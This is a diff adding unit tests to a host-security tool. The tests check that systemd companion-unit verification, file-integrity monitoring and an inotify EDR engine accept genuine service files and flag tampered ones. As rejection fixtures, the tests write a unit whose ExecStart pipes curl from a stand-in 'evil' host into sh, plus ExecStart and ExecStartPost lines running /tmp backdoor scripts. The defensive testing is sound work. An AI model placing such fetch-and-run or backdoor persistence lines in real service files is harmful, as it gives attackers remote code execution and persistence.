@@ -3021,5 +3021,200 @@ class TestKnowledgeTrainerSelfHealing(unittest.TestCase):
             self.assertTrue(os.path.isfile(os.path.join(tmp, "knowledge_gaps.resolved.jsonl")))
 
 
+class TestUnifiedSuiteAwareness(unittest.TestCase):
+    def test_verified_sentinel_companion_unit_accepts_genuine_and_rejects_tampered(self):
+        from sentinel_modules.security_utils import is_verified_sentinel_companion_unit
+
+        with tempfile.TemporaryDirectory() as tmp:
+            svc = os.path.join(tmp, "sentinel-console-bridge.service")
+            tmr = os.path.join(tmp, "sentinel-console-bridge.timer")
+
+            with open(svc, "w", encoding="utf-8") as f:
+                f.write(
+                    "[Unit]\nDescription=Sentinel Console Optional Read-Only Telemetry Bridge\n\n"
+                    "[Service]\nType=oneshot\n"
+                    "ExecStart=/usr/bin/python3 /opt/sentinel-console-bridge/sentinel_console_bridge.py "
+                    "--output /run/sentinel-console-bridge/snapshot.json\n"
+                )
+            os.chmod(svc, 0o644)
+            self.assertTrue(is_verified_sentinel_companion_unit(svc))
+
+            with open(tmr, "w", encoding="utf-8") as f:
+                f.write(
+                    "[Unit]\nDescription=Refresh Bridge\n\n"
+                    "[Timer]\nOnUnitActiveSec=30s\nUnit=sentinel-console-bridge.service\n"
+                )
+            os.chmod(tmr, 0o644)
+            self.assertTrue(is_verified_sentinel_companion_unit(tmr))
+
+            # Tampered ExecStart must be rejected
+            with open(svc, "w", encoding="utf-8") as f:
+                f.write("[Service]\nExecStart=/bin/bash -c 'curl http://evil | sh'\n")
+            self.assertFalse(is_verified_sentinel_companion_unit(svc))
+
+            # Timer with ExecStart must be rejected
+            with open(tmr, "w", encoding="utf-8") as f:
+                f.write("[Timer]\nUnit=sentinel-console-bridge.service\nExecStart=/bin/sh\n")
+            self.assertFalse(is_verified_sentinel_companion_unit(tmr))
+
+            # Symlink must be rejected
+            link_path = os.path.join(tmp, "link")
+            os.makedirs(link_path, exist_ok=True)
+            sym = os.path.join(link_path, "sentinel-console-bridge.service")
+            os.symlink(svc, sym)
+            self.assertFalse(is_verified_sentinel_companion_unit(sym))
+
+    def test_fim_auto_adopts_companion_unit_and_catches_later_tampering(self):
+        import logging
+
+        with tempfile.TemporaryDirectory() as tmp:
+            unit_dir = os.path.join(tmp, "systemd")
+            os.makedirs(unit_dir, exist_ok=True)
+            baseline_file = os.path.join(tmp, "baseline.json")
+            vault_dir = os.path.join(tmp, "vault")
+            cfg = {
+                "global": {
+                    "state_file": os.path.join(tmp, "state.json"),
+                    "baseline_storage_path": baseline_file,
+                    "vault_dir": vault_dir,
+                    "quarantine_dir": os.path.join(tmp, "quarantine"),
+                    "forensic_ledger_path": os.path.join(tmp, "ledger.jsonl"),
+                },
+                "local_sentinel": {
+                    "file_integrity": {
+                        "watched_files": [],
+                        "watched_globs": [os.path.join(unit_dir, "*.service")],
+                        "detect_new_persistence_files": True,
+                        "auto_revert_unauthorized_changes": True,
+                    }
+                },
+            }
+            logger = DummyLogger()
+            ex = self_healer.SafeExecutor(logger, dry_run=True, auto_yes=True)
+            sentinel = self_healer.LocalSentinelEngine(ex, logger, cfg)
+            sentinel.initialize_baseline()
+
+            # Install legitimate Sentinel Console bridge service after baseline exists
+            svc = os.path.join(unit_dir, "sentinel-console-bridge.service")
+            with open(svc, "w", encoding="utf-8") as f:
+                f.write(
+                    "[Unit]\nDescription=Bridge\n[Service]\nType=oneshot\n"
+                    "ExecStart=/usr/bin/python3 /opt/sentinel-console-bridge/sentinel_console_bridge.py\n"
+                )
+            os.chmod(svc, 0o644)
+
+            anoms = sentinel.check_file_integrity()
+            self.assertEqual(anoms, [], f"Genuine companion unit should be auto-adopted, got: {anoms}")
+            with open(baseline_file, "r", encoding="utf-8") as f:
+                saved_baseline = json.load(f)
+            self.assertIn(svc, saved_baseline)
+
+            # Tampering after adoption MUST be caught as FILE_INTEGRITY_COMPROMISED
+            with open(svc, "a", encoding="utf-8") as f:
+                f.write("ExecStartPost=/tmp/backdoor.sh\n")
+            anoms_after = sentinel.check_file_integrity()
+            self.assertEqual([a.code for a in anoms_after], ["FILE_INTEGRITY_COMPROMISED"])
+
+    def test_kernel_edr_runtime_state_and_companion_unit_handling(self):
+        import logging
+        from sentinel_modules.kernel_edr import IN_CLOSE_WRITE, KernelEDREngine
+
+        with tempfile.TemporaryDirectory() as tmp:
+            cfg = {
+                "global": {"state_file": os.path.join(tmp, "state.json")},
+                "kernel_edr": {"enabled": True, "realtime_inotify": True},
+            }
+            logger = logging.getLogger("test-unified-edr")
+            edr = KernelEDREngine(logger, cfg)
+
+            # Runtime state written by a live daemon PID is reflected by a separate CLI instance
+            edr._write_runtime_state(True, 24)
+            edr_cli = KernelEDREngine(logger, cfg)
+            st = edr_cli.get_status()
+            self.assertTrue(st["inotify_active"])
+            self.assertEqual(st["inotify_watches"], 24)
+
+            # Genuine companion unit write does not alert; tampered one does
+            svc = os.path.join(tmp, "sentinel-console-bridge.service")
+            with open(svc, "w", encoding="utf-8") as f:
+                f.write(
+                    "[Service]\n"
+                    "ExecStart=/usr/bin/python3 /opt/sentinel-console-bridge/sentinel_console_bridge.py\n"
+                )
+            os.chmod(svc, 0o644)
+            edr._handle_inotify_event(
+                {
+                    "path": svc,
+                    "base_path": tmp,
+                    "name": "sentinel-console-bridge.service",
+                    "mask": IN_CLOSE_WRITE,
+                    "is_dir": False,
+                    "is_temp": False,
+                }
+            )
+            self.assertEqual(edr.drain_realtime_findings(), [])
+
+            with open(svc, "w", encoding="utf-8") as f:
+                f.write("[Service]\nExecStart=/tmp/evil.sh\n")
+            edr._handle_inotify_event(
+                {
+                    "path": svc,
+                    "base_path": tmp,
+                    "name": "sentinel-console-bridge.service",
+                    "mask": IN_CLOSE_WRITE,
+                    "is_dir": False,
+                    "is_temp": False,
+                }
+            )
+            findings = edr.drain_realtime_findings()
+            self.assertEqual(len(findings), 1)
+            self.assertEqual(findings[0]["code"], "EDR_PERSISTENCE_MODIFIED_REALTIME")
+
+    def test_trainer_env_key_resolution_and_bridge_gap_fallback(self):
+        import pathlib
+        from sentinel_modules.knowledge_trainer import (
+            read_bridge_daemon_gaps,
+            resolve_gemini_api_key,
+            scoop_knowledge_gaps,
+        )
+
+        with tempfile.TemporaryDirectory() as tmp:
+            env_file = pathlib.Path(tmp) / ".env"
+            env_file.write_text("# comment\nGEMINI_API_KEY='unit-test-key-123'\n", encoding="utf-8")
+            with unittest.mock.patch.dict(os.environ, {}, clear=False):
+                os.environ.pop("GEMINI_API_KEY", None)
+                self.assertEqual(resolve_gemini_api_key(env_files=[env_file]), "unit-test-key-123")
+
+            snap = pathlib.Path(tmp) / "snapshot.json"
+            snap.write_text(
+                json.dumps(
+                    {
+                        "knowledge_gaps": {
+                            "daemon_unresolved_gaps": 1,
+                            "unresolved_entries": [
+                                {
+                                    "topic": "usbguard_triage",
+                                    "anomaly_code": "USBGUARD_DEVICE_BLOCKED",
+                                    "source": "self_reported_no_hallucination",
+                                    "what_was_unknown": "Blocked internal hub after reboot",
+                                    "timestamp_utc": "2026-12-06T00:31:36+00:00",
+                                }
+                            ],
+                        }
+                    }
+                ),
+                encoding="utf-8",
+            )
+            found_path, entries = read_bridge_daemon_gaps([snap])
+            self.assertEqual(found_path, snap)
+            self.assertEqual(len(entries), 1)
+
+            with unittest.mock.patch("sentinel_modules.knowledge_trainer.default_gap_ledger_paths", return_value=[]):
+                scooped = scoop_knowledge_gaps(None, bridge_snapshot_paths=[snap])
+            self.assertEqual(len(scooped), 1)
+            self.assertEqual(scooped[0]["anomaly_code"], "USBGUARD_DEVICE_BLOCKED")
+            self.assertEqual(scooped[0]["target_skill"], "usb_and_storage")
+
+
 if __name__ == "__main__":
     unittest.main()
